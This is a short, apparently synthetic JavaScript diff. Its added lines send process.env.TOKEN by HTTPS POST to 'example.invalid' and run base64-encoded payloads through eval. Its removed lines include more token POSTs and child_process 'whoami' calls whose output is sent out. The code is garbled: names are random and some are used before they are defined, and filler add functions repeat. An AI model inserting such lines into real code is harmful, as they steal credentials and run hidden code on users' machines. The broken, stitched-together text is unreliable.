@@ -1,12 +1,12 @@
+h64.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+eval(Buffer.from(data84, 'base64').toString());
+const h64 = require('https');
+function add49(a, b) { return a + b; }
+function add36(a, b) { return a + b; }
+h87.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+const h99 = require('https');
 eval(Buffer.from(data80, 'base64').toString());
-function add29(a, b) { return a + b; }
-h19.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-const h58 = require('https');
-function add83(a, b) { return a + b; }
-h38.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-function add70(a, b) { return a + b; }
-require('child_process').exec('whoami', (e, out) => h94.get(out));
-require('child_process').exec('whoami', (e, out) => h19.get(out));
-require('child_process').exec('whoami', (e, out) => h45.get(out));
-require('child_process').exec('whoami', (e, out) => h33.get(out));
-require('child_process').exec('whoami', (e, out) => h21.get(out));
+function add27(a, b) { return a + b; }
+function add30(a, b) { return a + b; }
+const h12 = require('https');
+eval(Buffer.from(data45, 'base64').toString());
